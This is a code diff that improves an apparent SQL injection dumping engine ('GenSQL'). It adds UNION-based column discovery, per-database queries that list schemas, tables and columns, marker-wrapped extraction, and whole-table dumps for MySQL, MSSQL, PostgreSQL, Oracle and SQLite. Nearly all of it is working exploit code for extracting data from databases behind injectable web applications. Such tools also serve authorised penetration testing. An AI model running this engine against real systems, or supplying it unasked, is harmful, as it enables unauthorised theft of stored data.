@@ -196,6 +196,38 @@ DUMP_PAYLOADS = {
 
 # Separator used between row values in group_concat output
 ROW_SEP = "|||"
+# Unit separator between columns inside one row (not valid in normal text fields)
+ROW_FIELD_SEP = "\x1f"
+# Markers the response must echo, so data is not confused with the page itself
+START_MARKER = "GENSQL_START"
+END_MARKER = "GENSQL_END"
+# A template's own quote and comment are replaced by the injection point's
+_TRAILING_COMMENT_RE = re.compile(r"\s*(?:--\s*-?|#)\s*$")
+
+# One query per DBMS, so table/column list extraction also fits the real context
+_DB_SQL = {
+    "mysql": "SELECT GROUP_CONCAT(schema_name) FROM information_schema.schemata",
+    "mssql": "SELECT STRING_AGG(name,'|') FROM sys.databases",
+    "postgresql": "SELECT STRING_AGG(datname,'|') FROM pg_database",
+    "oracle": "SELECT LISTAGG(username,'|') WITHIN GROUP (ORDER BY username) FROM all_users",
+    "sqlite": "SELECT GROUP_CONCAT(name,'|') FROM pragma_database_list",
+}
+
+_TABLE_SQL = {
+    "mysql": "SELECT GROUP_CONCAT(table_name) FROM information_schema.tables WHERE table_schema=DATABASE()",
+    "mssql": "SELECT STRING_AGG(TABLE_NAME,'|') FROM INFORMATION_SCHEMA.TABLES WHERE TABLE_TYPE='BASE TABLE'",
+    "postgresql": "SELECT STRING_AGG(tablename,'|') FROM pg_tables WHERE schemaname='public'",
+    "oracle": "SELECT LISTAGG(table_name,'|') WITHIN GROUP (ORDER BY table_name) FROM all_tables",
+    "sqlite": "SELECT GROUP_CONCAT(tbl_name,'|') FROM sqlite_master WHERE type='table'",
+}
+
+_COLUMN_SQL = {
+    "mysql": "SELECT GROUP_CONCAT(column_name ORDER BY ordinal_position) FROM information_schema.columns WHERE table_name='{tbl}'",
+    "mssql": "SELECT STRING_AGG(COLUMN_NAME,'|') FROM INFORMATION_SCHEMA.COLUMNS WHERE TABLE_NAME='{tbl}'",
+    "postgresql": "SELECT STRING_AGG(column_name,'|') FROM information_schema.columns WHERE table_name='{tbl}'",
+    "oracle": "SELECT LISTAGG(column_name,'|') WITHIN GROUP (ORDER BY column_id) FROM user_tab_columns WHERE table_name=UPPER('{tbl}')",
+    "sqlite": "SELECT GROUP_CONCAT(name,'|') FROM pragma_table_info('{tbl}')",
+}
 
 # ── Data type classifier ──────────────────────────────────────────────────────
 DATA_PATTERNS = {
@@ -253,7 +285,7 @@ class AdvancedDumpEngine:
 
     def __init__(self, dbms="mysql", requester=None, threads=4,
                  chunk_size=50, delay=0, timeout=10, verbose=True,
-                 checkpoint_file=None):
+                 checkpoint_file=None, prefix=None, suffix=None):
         """
         Args:
             dbms         : Database type (mysql/mssql/postgresql/oracle/sqlite)
@@ -264,6 +296,7 @@ class AdvancedDumpEngine:
             timeout      : Request timeout
             verbose      : Print progress
             checkpoint_file : Path to save/resume dump state
+            prefix, suffix  : the boundary the scan detected around the injection point
         """
         self.dbms = dbms.lower()
         self.payloads = DUMP_PAYLOADS.get(self.dbms, DUMP_PAYLOADS["mysql"])
@@ -274,6 +307,15 @@ class AdvancedDumpEngine:
         self.timeout = timeout
         self.verbose = verbose
         self.checkpoint_file = checkpoint_file
+        # The scan's own boundary beats the templates' hard-coded quote/comment,
+        # which only fit a quoted string context.
+        self.prefix = "'" if prefix is None else prefix
+        self.suffix = "-- -" if suffix is None else suffix
+        self.column_count = None
+        self.seed = ""
+        # Hard cap: blind modes can otherwise send millions of requests
+        self.request_budget = 5000
+        self.requests_sent = 0
         self._results = {}
         self._lock = threading.Lock()
         self._checkpoint = self._load_checkpoint()
@@ -287,15 +329,101 @@ class AdvancedDumpEngine:
         """Set the HTTP requester function: fn(payload) -> (code, body)."""
         self.requester = fn
 
+    def _wrap(self, payload):
+        """Put the detected prefix/suffix around a query fragment."""
+        text = (payload or "").strip()
+        unquoted = text.lstrip("'\"")
+        if unquoted != text:
+            text = unquoted.lstrip()
+        text = _TRAILING_COMMENT_RE.sub("", text).rstrip()
+        lead = self.prefix + " " if self.prefix and not self.prefix.endswith(" ") else self.prefix
+        trail = " " + self.suffix if self.suffix and not self.suffix.startswith(" ") else self.suffix
+        return "%s%s%s" % (lead, text, trail)
+
     def _inject(self, payload):
         """Send an injection payload; return response body or None."""
+        if self.requests_sent >= self.request_budget:
+            return None
         if self.delay:
             time.sleep(self.delay + random.uniform(0, self.delay * 0.2))
+        self.requests_sent += 1
         try:
-            code, body = self.requester(payload)
+            code, body = self.requester(self._wrap(payload))
             return body if code < 500 else None
         except Exception:
             return None
+
+    # ── Context-aware query pieces ────────────────────────────────────
+    def _text_cast(self, col):
+        """Cast a column to text so every DBMS returns the same shape."""
+        if self.dbms == "mysql":
+            return "CAST(%s AS CHAR)" % col
+        if self.dbms == "mssql":
+            return "CAST(%s AS NVARCHAR(MAX))" % col
+        if self.dbms == "postgresql":
+            return "CAST(%s AS TEXT)" % col
+        if self.dbms == "oracle":
+            return "TO_CHAR(%s)" % col
+        return "CAST(%s AS TEXT)" % col  # sqlite
+
+    def _aggregate(self, expression):
+        """Join the expression of every row into one string."""
+        if self.dbms == "mysql":
+            return "GROUP_CONCAT(%s SEPARATOR '%s')" % (expression, ROW_SEP)
+        if self.dbms == "mssql":
+            return "STRING_AGG(%s,'%s')" % (expression, ROW_SEP)
+        if self.dbms == "postgresql":
+            return "STRING_AGG(%s,'%s')" % (expression, ROW_SEP)
+        if self.dbms == "oracle":
+            return "LISTAGG(%s,'%s')" % (expression, ROW_SEP)
+        return "GROUP_CONCAT(%s,'%s')" % (expression, ROW_SEP)  # sqlite
+
+    def _join_fields(self, parts):
+        """Join column expressions with the field separator."""
+        literal = "'%s'" % ROW_FIELD_SEP
+        if self.dbms in ("mysql", "postgresql"):
+            return "CONCAT_WS(%s,%s)" % (literal, ",".join(parts))
+        if self.dbms == "mssql":
+            return "(%s)" % (" + %s + " % literal).join(parts)
+        return "(%s)" % (" || %s || " % literal).join(parts)
+
+    def _marked(self, expression):
+        """Wrap an expression so the response shows exactly where the data is."""
+        if self.dbms == "mysql":
+            return "CONCAT('%s',%s,'%s')" % (START_MARKER, expression, END_MARKER)
+        if self.dbms == "mssql":
+            return "'%s' + %s + '%s'" % (START_MARKER, expression, END_MARKER)
+        return "'%s' || %s || '%s'" % (START_MARKER, expression, END_MARKER)
+
+    def _union_select(self, expression):
+        """Pad the SELECT so the column count matches the original query."""
+        if self.column_count is None:
+            self.discover_columns()
+        count = max(1, self.column_count or 1)
+        parts = [expression] + ["NULL"] * (count - 1)
+        return "%sUNION SELECT %s" % (self.seed, ",".join(parts))
+
+    def discover_columns(self, max_columns=25):
+        """Find the original query's column count, and the value that starts it."""
+        # "0 " matches no row on most tables, so the UNION row is the first one
+        # even when the application adds its own LIMIT (e.g. LIMIT 0,1).
+        for seed in ("", "0 ", "1 "):
+            for count in range(1, max_columns + 1):
+                payload = "%sUNION SELECT %s" % (seed, ",".join(["NULL"] * count))
+                if self._inject(payload):
+                    self.seed = seed
+                    self.column_count = count
+                    return count
+        self.seed = ""
+        self.column_count = 0
+        return 0
+
+    def _scalar(self, sql):
+        """Run one query through UNION and return its single value."""
+        body = self._inject(self._union_select(self._marked("(%s)" % sql)))
+        if not body:
+            return None
+        return self._extract_between(body, START_MARKER, END_MARKER)
 
     # ── Value extraction helpers ──────────────────────────────────────
     def _extract_between(self, body, start_marker="GENSQL_START", end_marker="GENSQL_END"):
@@ -344,6 +472,8 @@ class AdvancedDumpEngine:
 
         rows = []
         for _row_idx in range(max_rows):
+            if self.requests_sent >= self.request_budget:
+                return rows
             value = ""
             for pos in range(1, max_len + 1):
                 try:
@@ -379,6 +509,8 @@ class AdvancedDumpEngine:
 
         rows = []
         for _ in range(max_rows):
+            if self.requests_sent >= self.request_budget:
+                return rows
             value = ""
             for pos in range(1, max_len + 1):
                 ch = self._bitwise_char(payload_tpl, pos, tbl, col)
@@ -392,43 +524,39 @@ class AdvancedDumpEngine:
     # ── UNION-based bulk dump ─────────────────────────────────────────
     def union_dump(self, tbl, columns, offset=0, limit=None, hex_encode=False):
         """
-        Dump rows via UNION SELECT with optional hex encoding to bypass filters.
+        Dump rows via UNION SELECT in the context the scan detected.
+        One request for the whole table: every row is joined, then split here.
         Returns list of row dicts.
         """
-        limit = limit or self.chunk_size
-        rows = []
+        columns = [c.strip() for c in (columns or []) if c and c.strip() != "*"]
+        if not columns or not tbl:
+            return []
+        if self.column_count is None:
+            self.discover_columns()
 
-        col_expr = ",".join(
-            ["HEX(%s)" % c if hex_encode else c for c in columns]
+        row_expr = self._join_fields(
+            ["COALESCE(%s,'')" % self._text_cast(c) for c in columns]
         )
-        tpl = self.payloads.get("hex_dump" if hex_encode else "dump", [""])[0]
-
-        payload = tpl.format(
-            cols=col_expr, tbl=tbl,
-            limit=limit, offset=offset
-        )
-        body = self._inject(payload)
+        select = self._union_select(self._marked(self._aggregate(row_expr)))
+        body = self._inject("%s FROM %s" % (select, tbl))
         if not body:
-            return rows
-
-        # Parse response — look for our separator
-        raw = self._extract_first_match(body, [
-            r"([0-9a-fA-F]{10,})" if hex_encode else r"([^<\r\n]{5,})",
-            r"<td>([^<]+)</td>",
-            r'"([^"]{5,})"',
-        ])
+            return []
+        raw = self._extract_between(body, START_MARKER, END_MARKER)
         if not raw:
-            return rows
+            return []
 
-        for row_str in raw.split(ROW_SEP):
-            parts = row_str.split("|")
-            if hex_encode:
-                parts = [self._hex_decode(p) for p in parts]
-            if len(parts) == len(columns):
-                rows.append(dict(zip(columns, parts)))
-            elif parts:
-                rows.append({"value": parts[0]})
+        rows = []
+        for item in raw.split(ROW_SEP):
+            fields = item.split(ROW_FIELD_SEP)
+            if len(fields) == len(columns):
+                rows.append(dict(zip(columns, fields)))
+            elif fields and fields[0]:
+                rows.append({columns[0]: item})
 
+        if offset:
+            rows = rows[offset:]
+        if limit:
+            rows = rows[:limit]
         return rows
 
     def _hex_decode(self, hex_str):
@@ -505,7 +633,11 @@ class AdvancedDumpEngine:
             print("[GenSQL][DUMP] Table: %s | Technique: %s | Max rows: %d"
                   % (tbl, technique, max_rows))
 
-        columns = columns or ["*"]
+        columns = [c for c in (columns or []) if c and c != "*"]
+        if not columns:
+            columns = self.get_columns(tbl)
+        if not columns:
+            columns = ["*"]
 
         # Check resume checkpoint
         ck_key = "%s.%s" % (tbl, ",".join(columns))
@@ -518,16 +650,17 @@ class AdvancedDumpEngine:
         all_rows = []
 
         if technique == "auto":
-            # Try union first (fastest), fall back progressively
+            # Try union first (fastest), then error-based. Blind extraction is
+            # hundreds of requests per cell, so it only runs when asked for.
             rows = self.union_dump(tbl, columns, hex_encode=hex_encode)
             if rows:
                 technique = "union"
             else:
                 rows = self.error_based_dump(tbl, columns[0])
-                if rows:
-                    technique = "error"
-                else:
-                    technique = "blind"
+                technique = "error" if rows else "none"
+                if not rows and self.verbose:
+                    print("[GenSQL][DUMP] Table %s: no rows via UNION or error. "
+                          "Retry with --blind or --bitwise if it is needed." % tbl)
 
         if technique == "union":
             offset = 0
@@ -690,57 +823,37 @@ class AdvancedDumpEngine:
 
     def get_databases(self):
         """List all databases on the server."""
-        for payload in self.payloads.get("dbs", []):
-            body = self._inject(payload)
-            if body:
-                val = self._extract_first_match(body, [
-                    r"<td>([^<]+)</td>",
-                    r'"([a-z_][a-z0-9_]*(?:\|[a-z_][a-z0-9_]*)+)"',
-                    r"([a-z_][a-z0-9_]*)(?:\|([a-z_][a-z0-9_]*))+",
-                ])
-                if val:
-                    return [d.strip() for d in val.split("|") if d.strip()]
-        return []
+        sql = _DB_SQL.get(self.dbms)
+        if not sql:
+            return []
+        value = self._scalar(sql)
+        return [part.strip() for part in (value or "").split("|") if part.strip()]
 
     def get_tables(self, db=None):
         """List tables in a database."""
-        db_hex = binascii.hexlify((db or "").encode()).decode() if db else ""
-        for tpl in self.payloads.get("tables", []):
-            payload = tpl.format(db=db or "", db_hex=db_hex, tbl="")
-            body = self._inject(payload)
-            if body:
-                val = self._extract_first_match(body, [
-                    r"<td>([^<]+)</td>",
-                    r'"([a-z_][a-z0-9_]*(?:\|[a-z_][a-z0-9_]*)*)"',
-                ])
-                if val:
-                    return [t.strip() for t in val.split("|") if t.strip()]
-        return []
+        sql = _TABLE_SQL.get(self.dbms)
+        if not sql:
+            return []
+        value = self._scalar(sql)
+        return [part.strip() for part in (value or "").split("|") if part.strip()]
 
     def get_columns(self, tbl, db=None):
         """List columns in a table."""
-        tbl_hex = binascii.hexlify(tbl.encode()).decode()
-        for tpl in self.payloads.get("columns", []):
-            payload = tpl.format(tbl=tbl, tbl_hex=tbl_hex, db=db or "")
-            body = self._inject(payload)
-            if body:
-                val = self._extract_first_match(body, [
-                    r"<td>([^<]+)</td>",
-                    r'"([a-z_][a-z0-9_]*(?:\|[a-z_][a-z0-9_]*)*)"',
-                ])
-                if val:
-                    return [c.strip() for c in val.split("|") if c.strip()]
-        return []
+        sql = _COLUMN_SQL.get(self.dbms)
+        if not sql or not tbl:
+            return []
+        value = self._scalar(sql.format(tbl=tbl.replace("'", "''")))
+        return [part.strip() for part in (value or "").split("|") if part.strip()]
 
     def get_row_count(self, tbl):
         """Get row count for a table."""
-        payload = self.payloads.get("count", "").format(tbl=tbl)
-        body = self._inject(payload)
-        if body:
-            m = re.search(r"\b(\d+)\b", body)
-            if m:
-                return int(m.group(1))
-        return -1
+        if not tbl:
+            return -1
+        value = self._scalar("SELECT COUNT(*) FROM %s" % tbl)
+        try:
+            return int((value or "").strip())
+        except (TypeError, ValueError):
+            return -1
 
     # ── Checkpoint system ─────────────────────────────────────────────
     def _load_checkpoint(self):
